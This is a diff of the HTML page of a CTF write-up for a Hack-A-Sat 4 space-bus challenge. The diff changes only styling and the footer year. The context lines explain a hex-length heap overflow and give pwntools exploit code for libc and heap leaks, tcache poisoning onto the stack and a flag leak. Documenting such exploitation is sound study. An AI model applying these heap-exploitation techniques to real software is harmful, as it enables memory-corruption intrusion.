@@ -13,9 +13,6 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 <link rel="canonical" href="/posts/hackasat4-magic-space-bussin/" />
 
 
-  
-
-
 
 
 <link rel="stylesheet" href="/assets/style.css">
@@ -151,7 +148,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 <p>The challenge itself offers a space bus with two pipes. We can post and receive messages from and to both pipes. Messages are read in the same order as they are posted. The messages can be provided as raw bytes or as hex.</p>
 <h1 id="vulnerability">Vulnerability<a href="#vulnerability" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h1>
 <p>While reading the source code, we identified a problem in case the message is provided as hex. The functions for calculating the payload length and allocating the buffer calculate the length differently:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C++" data-lang="C++"><span style="display:flex;"><span>size_t SB_Pipe<span style="color:#f92672">::</span>CalcPayloadLen(<span style="color:#66d9ef">bool</span> ishex, <span style="color:#66d9ef">const</span> std<span style="color:#f92672">::</span>string<span style="color:#f92672">&amp;</span> s){
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C++" data-lang="C++"><span style="display:flex;"><span>size_t SB_Pipe<span style="color:#f92672">::</span>CalcPayloadLen(<span style="color:#66d9ef">bool</span> ishex, <span style="color:#66d9ef">const</span> std<span style="color:#f92672">::</span>string<span style="color:#f92672">&amp;</span> s){
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span>(ishex <span style="color:#f92672">&amp;&amp;</span> (s.length() <span style="color:#f92672">%</span> <span style="color:#ae81ff">2</span> <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>)){
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> s.length() <span style="color:#f92672">/</span> <span style="color:#ae81ff">2</span>;
 </span></span><span style="display:flex;"><span>    }
@@ -169,7 +166,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>In combination with the parsing of the message payload, this results in two different useful cases when providing the payload as hex.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C++" data-lang="C++"><span style="display:flex;"><span>SB_Msg<span style="color:#f92672">*</span> SB_Pipe<span style="color:#f92672">::</span>ParsePayload(<span style="color:#66d9ef">const</span> std<span style="color:#f92672">::</span>string<span style="color:#f92672">&amp;</span> s, <span style="color:#66d9ef">bool</span> ishex, <span style="color:#66d9ef">uint8_t</span> pipe_id, <span style="color:#66d9ef">uint8_t</span> msg_id){
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C++" data-lang="C++"><span style="display:flex;"><span>SB_Msg<span style="color:#f92672">*</span> SB_Pipe<span style="color:#f92672">::</span>ParsePayload(<span style="color:#66d9ef">const</span> std<span style="color:#f92672">::</span>string<span style="color:#f92672">&amp;</span> s, <span style="color:#66d9ef">bool</span> ishex, <span style="color:#66d9ef">uint8_t</span> pipe_id, <span style="color:#66d9ef">uint8_t</span> msg_id){
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span>(s.length() <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>){
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#66d9ef">nullptr</span>;
 </span></span><span style="display:flex;"><span>    }
@@ -202,8 +199,8 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>If the length is even, a buffer of length <code>n/2</code> will be allocated in <code>AllocatePlBuff</code>. Since <code>CalcPayloadLen</code> also divides the length by two, only the first half of the payload will be written to the buffer, leaving the second half of the buffer untouched, resulting in a memory leak.</p>
 <p>If the length is odd, a buffer of length <code>(n-1)/2</code> will be allocated in <code>AllocatePlBuff</code>. Since <code>CalcPayloadLen</code> returns the exact length and <code>i</code> is always even, the last iteration of the loop will overflow the allocated buffer by one byte. Since the last hex char and the terminating null byte are copied to the translation buffer, the lower half of the overflown byte will be set to the provided hex value while the upper half will be set to zero. Furthermore, the length of the message is set to the length of the hex string, resulting in a buffer over-read when receiving a test message (message id 100).</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C++" data-lang="C++"><span style="display:flex;"><span>size_t StarTracker<span style="color:#f92672">::</span>test_msg(SB_Msg<span style="color:#f92672">*</span> msg){ <span style="color:#75715e">// 100
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C++" data-lang="C++"><span style="display:flex;"><span>size_t StarTracker<span style="color:#f92672">::</span>test_msg(SB_Msg<span style="color:#f92672">*</span> msg){ <span style="color:#75715e">// 100
+</span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span>(size_t i <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; i <span style="color:#f92672">&lt;</span> msg<span style="color:#f92672">-&gt;</span>size; i<span style="color:#f92672">++</span>){
 </span></span><span style="display:flex;"><span>        printf(<span style="color:#e6db74">&#34;%#x &#34;</span>, msg<span style="color:#f92672">-&gt;</span>data[i]);
 </span></span><span style="display:flex;"><span>    }
@@ -219,14 +216,14 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 
 
 <div class="goat svg-container ">
-  
-    <svg
-      xmlns="http://www.w3.org/2000/svg"
-      font-family="Menlo,Lucida Console,monospace"
-      
-        viewBox="0 0 472 281"
-      >
-      <g transform='translate(8,16)'>
+	
+		<svg
+			xmlns="http://www.w3.org/2000/svg"
+			font-family="Menlo,Lucida Console,monospace"
+			
+				viewBox="0 0 472 281"
+			>
+			<g transform='translate(8,16)'>
 <path d='M 104,0 L 112,0' fill='none' stroke='currentColor'></path>
 <path d='M 136,0 L 336,0' fill='none' stroke='currentColor'></path>
 <path d='M 96,32 L 104,32' fill='none' stroke='currentColor'></path>
@@ -384,8 +381,8 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 <text text-anchor='middle' x='456' y='148' fill='currentColor' style='font-size:1em'>a</text>
 </g>
 
-    </svg>
-  
+		</svg>
+	
 </div>
 <p>An arena is a collection of one or more large memory regions that share the same lists of free chunks. If only a small number of threads is used, each thread will have it&rsquo;s own arena. While the main arena is allocated close after the application, the other arenas will be mapped directly above the glibc. Since the challenge uses only one thread, the main arena will be used.</p>
 <p>Free chunks are stored in bins. There are five different bin types:</p>
@@ -414,7 +411,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 <p>When we receive a message, a new <code>SB_Msg</code> object is created for the message. After removing the message from the queue and freeing it&rsquo;s node, the message is printed or simply dropped. Finally the message and the metadata object are freed.</p>
 <h2 id="abstraction">Abstraction<a href="#abstraction" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Before we will write the exploit, let&rsquo;s first create two methods for sending and receiving messages to capsule the raw interaction with the challenge from the exploit for an easier and cleaner exploit script.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">post_message</span>(con: tube, msg_id: int, pipe_id: int, is_hex: bool, msg: bytes) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">post_message</span>(con: tube, msg_id: int, pipe_id: int, is_hex: bool, msg: bytes) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>    con<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&gt; &#34;</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;1&#34;</span>)
 </span></span><span style="display:flex;"><span>    con<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;msg_id: &#34;</span>, str(msg_id)<span style="color:#f92672">.</span>encode())
 </span></span><span style="display:flex;"><span>    con<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;pipe_id: &#34;</span>, str(pipe_id)<span style="color:#f92672">.</span>encode())
@@ -432,7 +429,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span></code></pre></div><p>After we now know all calls to <code>malloc</code> and <code>free</code> and have proper methods for allocating and freeing buffers, we can build our exploit.</p>
 <h2 id="leak-libc">Leak libc<a href="#leak-libc" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Let&rsquo;s start with leaking the address of the libc.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">leak_libc</span>(con):
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">leak_libc</span>(con):
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>(<span style="color:#ae81ff">0x3c1</span><span style="color:#f92672">*</span><span style="color:#ae81ff">2</span><span style="color:#f92672">-</span><span style="color:#ae81ff">3</span>))
 </span></span><span style="display:flex;"><span>    leak <span style="color:#f92672">=</span> recv_message(con, <span style="color:#ae81ff">0</span>)
 </span></span><span style="display:flex;"><span>    print(hexdump(leak))
@@ -447,7 +444,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span></code></pre></div><p>For the first message, we provide 0x77f hex characters. This carefully chosen message length fits the allocation of the last but one chunk needed for the input. Since the allocated chunk has a size of 0x3d0 bytes, the half byte overflow only overwrites an unused byte at the end of the chunk. To fit the input, a buffer of 0x781 bytes (chunk size: 0x790) is allocated. As the <code>SB_msg</code> object does not fit into one of the already allocated and freed chunks (0x30, 0x50, 0x90, 0x100, 0x1f0) and because all of these chunks reside in their tcache bins, which are only used for allocations of the same size, a new chunk is allocated directly after the chunk for the hex input. Thereby, the <code>SB_msg</code> chunk separates the input chunk from the top chunk. As a result, the input chunk will be freed into the unsorted bin. If we now receive the message, the <code>SB_msg</code> object will be reallocated from tcache and the message will be printed. As the message is stored in the chunk directly before the one the input buffer that was freed into the unsorted bin and because this chunk is the only chunk in that bin, the over-read will leak the address of the unsorted bin. With this leak, we can compute the address of the <code>program_invocation_short_name</code>, which is located <code>0x10c * 8</code> bytes after the unsorted bin.</p>
 <h2 id="leak-heap">Leak Heap<a href="#leak-heap" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Now it&rsquo;s time for leaking the heap. The input chunks from leaking the libc address are all behind one another and all but the largest one are in tcache. Since these chunks are the only one of their size, their next pointer will be NULL, i.e. leaking it will not reveal the heap address. Despite that, we don&rsquo;t need to add additional chunks of the same size, since we can leverage the protection against double free to leak the heap address. In older versions of glibc, such as the one used in this challenge, protection against double free is achieved by writing the address of the tcache struct to the backward pointer of the chunk. If a new chunk is added to tcache, this pointer will be checked and in case of a match, glibc will traverse the bin to prevent false positives. Since the tcache struct is located at the start of the heap, we can use it to compute the position of our relevant chunks.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">leak_heap</span>(con: tube) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">leak_heap</span>(con: tube) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>(<span style="color:#ae81ff">0x1e1</span><span style="color:#f92672">*</span><span style="color:#ae81ff">2</span><span style="color:#f92672">+</span><span style="color:#ae81ff">1</span>))
 </span></span><span style="display:flex;"><span>    leak <span style="color:#f92672">=</span> recv_message(con, <span style="color:#ae81ff">0</span>)
 </span></span><span style="display:flex;"><span>    print(hexdump(leak))
@@ -468,14 +465,14 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 
 
 <div class="goat svg-container ">
-  
-    <svg
-      xmlns="http://www.w3.org/2000/svg"
-      font-family="Menlo,Lucida Console,monospace"
-      
-        viewBox="0 0 696 345"
-      >
-      <g transform='translate(8,16)'>
+	
+		<svg
+			xmlns="http://www.w3.org/2000/svg"
+			font-family="Menlo,Lucida Console,monospace"
+			
+				viewBox="0 0 696 345"
+			>
+			<g transform='translate(8,16)'>
 <path d='M 104,0 L 120,0' fill='none' stroke='currentColor'></path>
 <path d='M 136,0 L 432,0' fill='none' stroke='currentColor'></path>
 <path d='M 448,0 L 472,0' fill='none' stroke='currentColor'></path>
@@ -676,11 +673,11 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 <text text-anchor='middle' x='680' y='292' fill='currentColor' style='font-size:1em'>a</text>
 </g>
 
-    </svg>
-  
+		</svg>
+	
 </div>
 <p>Since we later want to overwrite parts of the fake chunk, we write a utility function for this. In order to alter the fake chunk, we first have to change the contents of the big chunk that contains the start of the fake chunk. As the big chunk is not needed afterwards and since we may want to reallocate it later for other changes to the fake chunk, we can free it directly afterwards.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">change_fake_chunk</span>(con: tube, size: int, forward: int, backward: int<span style="color:#f92672">=</span><span style="color:#ae81ff">0</span>) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">change_fake_chunk</span>(con: tube, size: int, forward: int, backward: int<span style="color:#f92672">=</span><span style="color:#ae81ff">0</span>) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>    payload <span style="color:#f92672">=</span> flat({
 </span></span><span style="display:flex;"><span>            <span style="color:#75715e"># size</span>
 </span></span><span style="display:flex;"><span>            <span style="color:#ae81ff">0x388</span>: size <span style="color:#f92672">|</span> <span style="color:#ae81ff">1</span>,
@@ -693,7 +690,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, payload<span style="color:#f92672">.</span>hex()<span style="color:#f92672">.</span>encode() <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;0&#34;</span>)
 </span></span><span style="display:flex;"><span>    recv_message(con, <span style="color:#ae81ff">0</span>)
 </span></span></code></pre></div><p>After preparing the fake chunk, we can now free the 0x100 chunk that we saved for later. As it cannot be freed into tcache since it is full, it will be merged with the prepared fake chunk and the resulting chunk will be appended to the unsorted bin.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">create_fake_chunk_0x140</span>(con: tube, base_address: int) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">create_fake_chunk_0x140</span>(con: tube, base_address: int) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e"># allocate second Node object outside first big chunk</span>
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>(<span style="color:#ae81ff">0x781</span><span style="color:#f92672">*</span><span style="color:#ae81ff">2</span><span style="color:#f92672">+</span><span style="color:#ae81ff">1</span>))
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span><span style="color:#ae81ff">1001</span>)
@@ -719,7 +716,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span><span style="display:flex;"><span>create_fake_chunk_0x140(io, chunk_3c1_content)
 </span></span></code></pre></div><h2 id="get-a-chunk-on-the-stack">Get a chunk on the stack<a href="#get-a-chunk-on-the-stack" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Now we can move a chunk to the stack. In order to achieve this, we have to overwrite the next pointer of a free tcache chunk with the address of <code>program_invocation_short_name</code> calculated previously when we leaked the address of libc. To furthermore be able to allocate chunks at these addresses, the counter of the tcache bin needs to be adjusted. Since we want to allocate three chunks (our fake chunk, the one in libc and the one onto the stack), we first have to free the fake chunk and two other chunks of the same size to the corresponding tcache bin. Since tcache bins are handled like stacks, i.e. the last chunk freed will be malloced first, our fake chunk must be freed last. To accomplish this, we will malloc the fake chunk in the first pipe and use the second pipe for the remaining chunks. After the tcache bin is prepared with the correct amount of chunks, we can alter the next pointer of the fake chunk with our target. In order to not mess with adjacent chunks, we provide an even amount of hex chunks and thereby don&rsquo;t write the full chunk.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">prepare_malloc_target</span>(con: tube, target: int, size: int<span style="color:#f92672">=</span><span style="color:#ae81ff">0x140</span>) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">prepare_malloc_target</span>(con: tube, target: int, size: int<span style="color:#f92672">=</span><span style="color:#ae81ff">0x140</span>) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e"># allocate fake chunk</span>
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>((size<span style="color:#f92672">-</span><span style="color:#ae81ff">8</span>)<span style="color:#f92672">*</span><span style="color:#ae81ff">2</span>))
 </span></span><span style="display:flex;"><span>
@@ -740,7 +737,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>prepare_malloc_target(io, stack_pointer, SIZE)
 </span></span></code></pre></div><p>After we prepared and correctly linked the tcache chunks, we can allocate the chunk onto the stack.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># dereference next pointers</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># dereference next pointers</span>
 </span></span><span style="display:flex;"><span>post_message(io, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>((SIZE<span style="color:#f92672">-</span><span style="color:#ae81ff">8</span>)<span style="color:#f92672">*</span><span style="color:#ae81ff">2</span>))
 </span></span><span style="display:flex;"><span>post_message(io, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>((SIZE<span style="color:#f92672">-</span><span style="color:#ae81ff">8</span>)<span style="color:#f92672">*</span><span style="color:#ae81ff">2</span>))
 </span></span><span style="display:flex;"><span>
@@ -753,7 +750,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span></code></pre></div><p>Unfortunately, the leak part of the stack does not contain the flag. If we dump the end of the stack in gdb and compare it with our outputs, we notice, that we dumped the area after the flag. In order to dump the flag, we have to shrink our buffer.</p>
 <h2 id="shrink-fake-chunk">Shrink fake chunk<a href="#shrink-fake-chunk" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>In order to shrink the fake chunk, we first have to move it from the unsorted bin to tcache, since allocating and freeing chunks from unsorted bin triggers a bunch of tests that are hard to circumvent in our current situation. In contrast, tcache features much less and much weaker checks, such that we only have to change the size in the header of the fake chunk while it is allocated. For leaking the variable part at the end of the flag, a chunk size of 0x80 with an input of an odd number of hex chars is sufficient, while a chunk size of 0x70 with an even number of hex chars results in the constant front part of the flag being leaked.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">shrink_fake_chunk</span>(con: tube, new_size: int) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">shrink_fake_chunk</span>(con: tube, new_size: int) <span style="color:#f92672">-&gt;</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>    post_message(con, <span style="color:#ae81ff">100</span>, <span style="color:#ae81ff">0</span>, <span style="color:#66d9ef">True</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;f&#34;</span><span style="color:#f92672">*</span>(<span style="color:#ae81ff">0x138</span><span style="color:#f92672">*</span><span style="color:#ae81ff">2</span>))
 </span></span><span style="display:flex;"><span>    change_fake_chunk(con, new_size, <span style="color:#ae81ff">0</span>)
 </span></span><span style="display:flex;"><span>    recv_message(con, <span style="color:#ae81ff">0</span>)
@@ -764,7 +761,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
 </span></span><span style="display:flex;"><span>shrink_fake_chunk(io, SIZE)
 </span></span></code></pre></div><h2 id="full-exploit-script">Full exploit script<a href="#full-exploit-script" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Together with the typical pwntools boiler plate code and some adjustments for Hack-A-Sat, we get the full exploit script:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env python3</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env python3</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># -*- coding: utf-8 -*-</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
 </span></span><span style="display:flex;"><span>
@@ -1012,7 +1009,7 @@ Don&#39;t trust me? Fine. You&#39;re more than welcome to test my spacebus imple
   <div class="footer__inner">
     
       <div class="copyright copyright--user">
-        <span>© 2021-2024 CyberTaskForce Zero</span>
+        <span>© 2021-2024, 2026 CyberTaskForce Zero</span>
     
         <span>:: Theme made by <a href="https://twitter.com/panr">panr</a></span>
       </div>
